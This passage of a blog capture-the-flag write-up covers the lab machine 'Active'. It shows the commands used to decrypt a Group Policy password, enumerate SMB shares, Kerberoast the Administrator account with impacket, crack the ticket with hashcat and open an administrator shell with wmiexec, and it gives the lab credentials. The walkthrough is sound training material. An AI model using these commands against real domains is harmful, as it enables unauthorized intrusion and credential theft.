+<p><img loading="lazy" width="1896" height="317" src="/media/articles/active/9ba80d1d4be0ad1be53d6415b8af6a13.png" alt=""></p>
+<h2 id="initial-foothold">Initial Foothold</h2>
+<p>the Group.xml password i decrypted using <code>gpp-decrypt</code>, gave me the plaintext password <code>GPPstillStandingStrong2k18</code> for SVC_TGS.</p>
+<p><img loading="lazy" width="1249" height="294" src="/media/articles/active/2abfb71204b29197e22ecfe56a3862f4.png" alt=""></p>
+<p>now using this user and password to check what shares can we access</p>
+<p><img loading="lazy" width="1425" height="703" src="/media/articles/active/0a81e977b7040afc79e406c728d66517.png" alt=""></p>
+<p>got read access to NETLOGON, Replication, SYSVOL, and Users. looks like we can access the Users share, running <code>smbmap</code> on the <code>Users</code> share with the user SVC_TGS:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>smbmap -d active.htb -u SVC_TGS -p GPPstillStandingStrong2k18 -H 10.129.79.36 -r Users --depth 3</span></span></code></pre>
+<p>browsing the SVC_TGS user folder, spotted a user.txt file sitting on the Desktop.</p>
+<p><img loading="lazy" width="1442" height="948" src="/media/articles/active/4e3220a05421119d96faa9dc92eda3c5.png" alt=""></p>
+<p>i was able to find user.txt which is the flag we need for user, which means we have user level privileges, for which i needed to use smbclient to get the foothold. connected to the Users share, navigated to SVC_TGS\Desktop, and pulled the file down.</p>
+<p><img loading="lazy" width="1685" height="679" src="/media/articles/active/21f194ec86dfe7188e3a7d98520fe1da.png" alt=""></p>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h4 id="enumerating-users">Enumerating Users</h4>
+<p>now using the GetADUsers module from impacket to get:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>impacket-GetADUsers -all active.htb/svc_tgs -dc-ip 10.129.79.36</span></span></code></pre>
+<p>this returned the list of domain users: Administrator, Guest, krbtgt, and SVC_TGS, with their password last set and last logon times.</p>
+<p><img loading="lazy" width="1432" height="433" src="/media/articles/active/5e6b71bc0a10afc9a7f6fcc66b09d918.png" alt=""></p>
+<h4 id="kerberoasting">Kerberoasting</h4>
+<p>now getting its GetUserSPNs module to check which user is vulnerable to a kerberoasting attack:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>impacket-GetUserSPNs active.htb/svc_tgs -dc-ip 10.129.79.36 </span></span></code></pre>
+<p>the output showed the Administrator account has an SPN set (active/CIFS:445).</p>
+<p><img loading="lazy" width="1901" height="332" src="/media/articles/active/4ff31d97b84dbf4e80fd90b2ec8e0437.png" alt=""></p>
+<p>we can now use the <code>-request</code> flag to get the Kerberos ticket:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>impacket-GetUserSPNs active.htb/svc_tgs -dc-ip 10.129.79.36 -request</span></span></code></pre>
+<p>this returned the Kerberos ticket as a crackable hash for the Administrator account.</p>
+<p><img loading="lazy" width="1904" height="700" src="/media/articles/active/ae3028eccf76a5aaddbc23ed5580513e.png" alt=""></p>
+<p>I used hashcat mode 13100 to crack the ticket and recover the plaintext password.</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>hashcat -m 13100 -a 0 ticket.hash /usr/share/wordlists/rockyou.txt</span></span></code></pre>
+<p>the pass is <code>Ticketmaster1968</code></p>
+<p><img loading="lazy" width="847" height="221" src="/media/articles/active/d60aaa54349bee648f051a421364d2fb.png" alt=""></p>
+<h4 id="getting-a-shell">Getting a Shell</h4>
+<p>now using evilwinrm to get the administrator shell</p>
+<p><img loading="lazy" width="1883" height="460" src="/media/articles/active/f49cb146ca2d36db8fe113f12d27ec29.png" alt=""></p>
+<p>it did not work, connection refused, so used <code>wmiexec</code> module from impacket to get the shell instead. running <code>whoami</code> confirmed a shell as active\administrator.</p>
+<p><img loading="lazy" width="948" height="312" src="/media/articles/active/d5927e1913eade2e8af453b15facb6a4.png" alt=""></p>
+<p>and just like that, Active is rooted, domain admin in hand</p>
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ul>
+<li>always check for anonymous/null session access on SMB shares, it can expose a lot</li>
+<li>SYSVOL/Replication shares can hold old GPP Groups.xml files with cpassword fields, these are decryptable with the public GPP key (gpp-decrypt)</li>
+<li>once you have any domain creds, check for Kerberoastable accounts (SPNs set) with GetUserSPNs</li>
+<li>cracking kerberos tickets needs decent hardware/RAM, low resources can make hashcat painfully slow</li>
+<li>if evil-winrm fails, impacket’s wmiexec is a good alternative for getting a shell</li>
+</ul>
+</div></article><aside class="toc-desktop" data-pagefind-ignore><div class="toc-sticky"><p><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-list"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="M3 5h.01" />
+  <path d="M3 12h.01" />
+  <path d="M3 19h.01" />
+  <path d="M8 5h13" />
+  <path d="M8 12h13" />
+  <path d="M8 19h13" />
+</svg>
+On this page</p><nav aria-label="Article contents"><ul><li class="depth-2"><a href="#overview">Overview</a></li><li class="depth-2"><a href="#notes">Notes</a></li><li class="depth-2"><a href="#enumeration">Enumeration</a></li><li class="depth-4"><a href="#nmap-scan">Nmap Scan:</a></li><li class="depth-4"><a href="#smb-share-enumeration">SMB Share Enumeration</a></li><li class="depth-4"><a href="#group-policy-preferences">Group Policy Preferences</a></li><li class="depth-2"><a href="#initial-foothold">Initial Foothold</a></li><li class="depth-2"><a href="#privilege-escalation">Privilege Escalation</a></li><li class="depth-4"><a href="#enumerating-users">Enumerating Users</a></li><li class="depth-4"><a href="#kerberoasting">Kerberoasting</a></li><li class="depth-4"><a href="#getting-a-shell">Getting a Shell</a></li><li class="depth-2"><a href="#key-takeaways">Key Takeaways</a></li></ul></nav><a class="to-top" href="#article-top"><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-arrow-up"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="m5 12 7-7 7 7" />
+  <path d="M12 19V5" />
+</svg>
+Back to top</a></div></aside></div><footer class="article-end"><div class="end-row"><a href="/blog/">All articles</a><a class="to-top" href="#article-top"><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-arrow-up"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="m5 12 7-7 7 7" />
+  <path d="M12 19V5" />
+</svg>
+Back to top</a></div><nav aria-label="Adjacent articles"><a href="/blog/escape-write-up/"><span>Previous</span>Escape</a></nav></footer><div class="reading-progress" aria-hidden="true" hidden></div><template id="code-tools"><div class="code-toolbar" data-pagefind-ignore><button type="button" class="copy-code"><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-copy"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <rect width="14" height="14" x="8" y="8" rx="2" ry="2" />
+  <path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2" />
+</svg>
+<span aria-live="polite">Copy code</span></button></div></template><dialog aria-label="Expanded image"><form method="dialog"><button type="button" data-zoom>Actual size</button> <button autofocus>Close image</button></form><div class="zoom-view"></div></dialog></div></main><footer class="site-footer"><div class="wrap footer-inner"><div><p><strong>HunterSploit</strong> · Security research and technical writing</p><p>© 2026 HunterSploit</p></div><nav class="link-row" aria-label="Footer"><a href="https://github.com/Hunter-Sploit">GitHub</a><a href="https://www.linkedin.com/in/huntersploit/">LinkedIn</a><a href="https://x.com/HunterSploit">X / Twitter</a></nav></div></footer><script type="module">var e=document.querySelector(`.theme-button`);if(e){let t=document.documentElement;e.hidden=!1,e.setAttribute(`aria-pressed`,String(t.dataset.theme===`light`)),e.addEventListener(`click`,()=>{let n=t.dataset.theme===`light`?`dark`:`light`;t.dataset.theme=n,e.setAttribute(`aria-pressed`,String(n===`light`));try{localStorage.setItem(`huntersploit-theme`,n)}catch{}})}var t=document.querySelector(`.mobile-nav`),n=t?.querySelector(`summary`);t&&n&&(t.addEventListener(`keydown`,e=>{e.key===`Escape`&&t.open&&(e.preventDefault(),t.open=!1,n.focus())}),document.addEventListener(`click`,e=>{t.open&&e.target instanceof Node&&!t.contains(e.target)&&(t.open=!1)}),t.addEventListener(`focusout`,e=>{e.relatedTarget instanceof Node&&!t.contains(e.relatedTarget)&&(t.open=!1)}));</script></body></html><script type="module">var e=document.querySelector(`.article-body`),t=document.querySelector(`#code-tools`),n={sh:`Shell`,bash:`Bash`,text:`Text`,plaintext:`Text`,js:`JavaScript`,ts:`TypeScript`,yml:`YAML`,yaml:`YAML`,py:`Python`,python:`Python`,json:`JSON`};for(let r of e.querySelectorAll(`pre`)){let e=r.querySelector(`code`)??r,i=document.createElement(`div`);i.className=`code-frame`,i.append(t.content.cloneNode(!0));let a=r.dataset.language||`Code`,o=Object.hasOwn(n,a)?n[a]:a,s=i.querySelector(`button`),c=s.querySelector(`span`);s.setAttribute(`aria-label`,`Copy code · `+o);let l;s.addEventListener(`click`,async()=>{clearTimeout(l);try{await navigator.clipboard.writeText(e.textContent??``),s.toggleAttribute(`data-success`,!0),c.textContent=`Copied`}catch{s.removeAttribute(`data-success`),c.textContent=`Copy failed`}l=window.setTimeout(()=>{c.textContent=`Copy code`,s.removeAttribute(`data-success`)},2200)}),r.before(i),i.append(r)}for(let t of e.querySelectorAll(`table`)){let e=document.createElement(`div`);e.className=`table-scroll`,e.setAttribute(`role`,`region`),e.setAttribute(`aria-label`,t.caption?.textContent||`Article table`),t.before(e),e.append(t),new ResizeObserver(()=>{e.tabIndex=e.scrollWidth>e.clientWidth?0:-1}).observe(e)}var r=document.querySelector(`.reader dialog`),i=r.querySelector(`.zoom-view`),a=r.querySelector(`[data-zoom]`);for(let t of e.querySelectorAll(`img`)){let e=t.closest(`picture`)??t,n=e.parentElement;if(n?.matches(`p`)&&n.childElementCount===1&&!n.textContent?.trim()){let r=document.createElement(`figure`);if(n.replaceWith(r),r.append(e),t.title){let e=document.createElement(`figcaption`);e.textContent=t.title,r.append(e)}}if(!r.showModal||t.closest(`a,button`))continue;let o=document.createElement(`button`);o.type=`button`,o.className=`expand-image`;let s=t.alt||t.title||`Article image`;o.setAttribute(`aria-label`,`Expand image: `+s),o.setAttribute(`aria-haspopup`,`dialog`),e.before(o),o.append(e),o.addEventListener(`click`,()=>{let e=new Image;e.src=t.currentSrc||t.src,e.alt=t.alt,i.replaceChildren(e),r.setAttribute(`aria-label`,s),a.textContent=`Actual size`,e.onclick=a.onclick=()=>{let t=e.classList.toggle(`actual-size`);a.textContent=t?`Fit image`:`Actual size`,i.tabIndex=t?0:-1},r.showModal(),r.addEventListener(`close`,()=>{i.replaceChildren(),a.onclick=null,i.tabIndex=-1,o.focus({preventScroll:!0})},{once:!0})})}var o=document.querySelector(`.toc-mobile`),s=[...document.querySelectorAll(`.toc-desktop nav a, .toc-mobile nav a`)],c=[...e.querySelectorAll(`h2[id], h3[id], h4[id]`)],l=document.querySelector(`.reading-progress`),u=document.querySelector(`.toc-sticky nav`),d=document.querySelector(`.site-header`),f;function p(){let t=parseFloat(getComputedStyle(document.documentElement).scrollPaddingTop)||d.offsetHeight,n=e.getBoundingClientRect(),r=(t-n.top)/Math.max(1,n.height-innerHeight+t);l.style.transform=`scaleX(`+Math.min(1,Math.max(0,r))+`)`;let i=scrollY+innerHeight>=document.documentElement.scrollHeight-2?c.at(-1):c.findLast(e=>e.getBoundingClientRect().top<=t+3);if(i!==f){f=i;for(let e of s)if(i&&decodeURIComponent(e.hash.slice(1))===i.id){if(e.setAttribute(`aria-current`,`location`),u?.contains(e)&&u.clientHeight&&!u.matches(`:focus-within`)){let t=e.getBoundingClientRect().top-u.getBoundingClientRect().top;(t<0||t+e.offsetHeight>u.clientHeight)&&(u.scrollTop+=t-u.clientHeight/2)}}else e.removeAttribute(`aria-current`)}}o?.querySelectorAll(`a`).forEach(e=>e.addEventListener(`click`,e=>{e.ctrlKey||e.metaKey||e.shiftKey||e.altKey||(o.open=!1)})),l.hidden=!1,addEventListener(`scroll`,p,{passive:!0}),addEventListener(`resize`,p),addEventListener(`hashchange`,p),new ResizeObserver(p).observe(e),p();</script>
